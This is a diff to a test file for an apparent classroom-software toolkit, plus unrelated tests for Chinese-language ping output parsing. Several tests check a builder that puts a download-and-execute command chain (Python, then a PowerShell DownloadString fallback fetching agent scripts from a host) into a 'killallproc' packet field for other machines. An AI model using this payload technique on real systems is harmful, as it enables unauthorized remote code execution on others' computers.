@@ -536,12 +536,22 @@ def test_agent_python_mode():
     text = src.decode("utf-8")
     assert AP.SRV_TOKEN not in text and AP.PORT_TOKEN not in text, "参数未注入"
 
+    # auto 链：py -3 排第一（py 启动器只会拉起 Python 3；PATH 里的 python
+    # 可能是指向 Python 2 的老安装或 Store 别名），后面依次 python3 / python。
     cmd3 = AP.build_py_cmd3("10.13.0.200", 8080)
     payload = _json.dumps({"type": "killallproc", "cmd1": "", "cmd3": cmd3},
                           separators=(",", ":"), ensure_ascii=False)
     assert len(payload.encode("utf-8")) <= 1023, len(payload)
-    assert cmd3.startswith('python -c "') and "py -3" in cmd3 and "python3" in cmd3
-    assert "/agent.py" in cmd3
+    assert cmd3.startswith('py -3 -c "'), cmd3[:40]
+    assert "python3" in cmd3 and "|| python -c" in cmd3, cmd3
+    assert "/agent.py" in cmd3 and "powershell" not in cmd3
+    # 给了 ps_path 才追加 PowerShell 兜底，且整条链仍塞得进 9030 单包
+    fb = AP.build_py_cmd3("10.13.0.200", 8080, ps_path="/agent.ps1")
+    assert fb.count("DownloadString") == 1 and "/agent.ps1" in fb, fb
+    assert "|| powershell" in fb, fb
+    fb_payload = _json.dumps({"type": "killallproc", "cmd1": "", "cmd3": fb},
+                             separators=(",", ":"), ensure_ascii=False)
+    assert len(fb_payload.encode("utf-8")) <= 1023, len(fb_payload)
     one = AP.build_py_cmd3("10.13.0.200", 8080, interp="py -3")
     assert one.startswith('py -3 -c "') and "||" not in one
 
@@ -554,7 +564,12 @@ def test_agent_python_mode():
             "http://127.0.0.1:%d%s" % (sess.http_port, sess.script_path), timeout=5).read()
         assert sess.script_path == "/agent.py", sess.script_path
         assert b"def main()" in body, body[:80]
-        assert "/agent.py" in sess.cmd3("127.0.0.1")
+        cmd = sess.cmd3("127.0.0.1")
+        assert "/agent.py" in cmd and "/agent.ps1" in cmd, cmd
+        # Python 模式也必须能取到 PS 脚本，否则兜底命令只会拿到 404
+        ps = urllib.request.urlopen(
+            "http://127.0.0.1:%d/agent.ps1" % sess.http_port, timeout=5).read()
+        assert b"$ErrorActionPreference" in ps and b"def main()" not in ps, ps[:60]
     finally:
         sess.stop()
 
@@ -2405,6 +2420,83 @@ def test_player_module():
             time.sleep(0.02)
         assert quick.alive() is False, "立刻退出的进程应判定为不在运行"
 
+def test_ping_rtt_parsing():
+    """中文 Windows 的 ping 输出必须能取出 RTT。
+
+    旧正则写死 time=，而中文版输出是「时间<1ms」「时间=3ms」，于是延迟列
+    恒为 0.0。这里用 GBK 字节 + 假 subprocess 复现两种语言。
+    """
+    from oseasy_toolkit.features.scan import probe as P
+
+    class _Done(object):
+        def __init__(self, code, out):
+            self.returncode = code
+            self.stdout = out
+
+    orig_run = P.subprocess.run
+    orig_name = P.os.name
+    try:
+        P.os.name = "nt"
+        cn = ("正在 Ping 192.168.1.1 具有 32 字节的数据:\r\n"
+              "来自 192.168.1.1 的回复: 字节=32 时间<1ms TTL=64\r\n").encode("gbk")
+        P.subprocess.run = lambda *a, **k: _Done(0, cn)
+        assert P.ping("192.168.1.1", 0.5) == 0.0
+        # GBK 解码成功：文本里不该出现替换符
+        assert "\ufffd" not in P._ping_text(cn)
+
+        cn2 = ("来自 192.168.1.2 的回复: 字节=32 时间=3ms TTL=64\r\n").encode("gbk")
+        P.subprocess.run = lambda *a, **k: _Done(0, cn2)
+        assert P.ping("192.168.1.2", 0.5) == 3.0
+
+        en = b"Reply from 10.0.0.1: bytes=32 time=12ms TTL=64"
+        P.subprocess.run = lambda *a, **k: _Done(0, en)
+        assert P.ping("10.0.0.1", 0.5) == 12.0
+
+        en2 = b"Reply from 10.0.0.2: bytes=32 time<1ms TTL=64"
+        P.subprocess.run = lambda *a, **k: _Done(0, en2)
+        assert P.ping("10.0.0.2", 0.5) == 0.0
+
+        # 只有 TTL（精简版 ping 不打印时延）也要算可达
+        P.subprocess.run = lambda *a, **k: _Done(0, b"TTL=64")
+        assert P.ping("10.0.0.3", 0.5) == 0.0
+
+        P.subprocess.run = lambda *a, **k: _Done(1, b"")
+        assert P.ping("10.0.0.4", 0.5) is None
+    finally:
+        P.subprocess.run = orig_run
+        P.os.name = orig_name
+    # 展示层：亚毫秒写 "<1"，未知写 "-"
+    from oseasy_toolkit.app.gui.scan_dialog import rtt_text
+    assert rtt_text(0.0) == "<1" and rtt_text(None) == "-"
+    assert rtt_text(3.0) == "3.0" and rtt_text(0.4) == "<1"
+
+
+def test_agent_script_routes():
+    """脚本分发要能同时给 /agent.py 与 /agent.ps1，并把下载记进日志。"""
+    import urllib.error
+    import urllib.request
+    from oseasy_toolkit.features.agent.script_server import ScriptServer
+
+    logs = []
+    srv = ScriptServer("127.0.0.1", 0, b"PY-BODY", "/agent.py",
+                       extra_paths={"/agent.ps1": b"PS-BODY"},
+                       on_log=lambda t, tag="info": logs.append((tag, t))).start()
+    try:
+        base = "http://127.0.0.1:%d" % srv.port
+        assert urllib.request.urlopen(base + "/agent.py", timeout=5).read() == b"PY-BODY"
+        assert urllib.request.urlopen(base + "/agent.ps1", timeout=5).read() == b"PS-BODY"
+        try:
+            urllib.request.urlopen(base + "/nope", timeout=5)
+        except urllib.error.HTTPError as exc:
+            assert exc.code == 404, exc.code
+        else:
+            raise AssertionError("未知路径没有返回 404")
+        text = " | ".join(t for _tag, t in logs)
+        assert "/agent.py" in text and "/agent.ps1" in text, logs
+        assert "404" in text, logs
+    finally:
+        srv.stop()
+
 def test_package_scope():
     """打包脚本的收录范围：latest 只含运行代码，不带 docs/tests/截图。"""
     import importlib.util
@@ -2513,6 +2605,8 @@ def main():
     check("解锁-键盘驱动与循环", test_unlock_driver_and_engine)
     check("其他-广播画面直连(收流/重组/TS)", test_livecast_protocol)
     check("其他-播放器命令与起停", test_player_module)
+    check("中文 ping 延迟解析", test_ping_rtt_parsing)
+    check("脚本分发双路径(py/ps1)", test_agent_script_routes)
     check("打包脚本收录范围(latest 只含运行代码)", test_package_scope)
     check("无未定义全局名(漏 import)", test_no_undefined_globals)
     print()
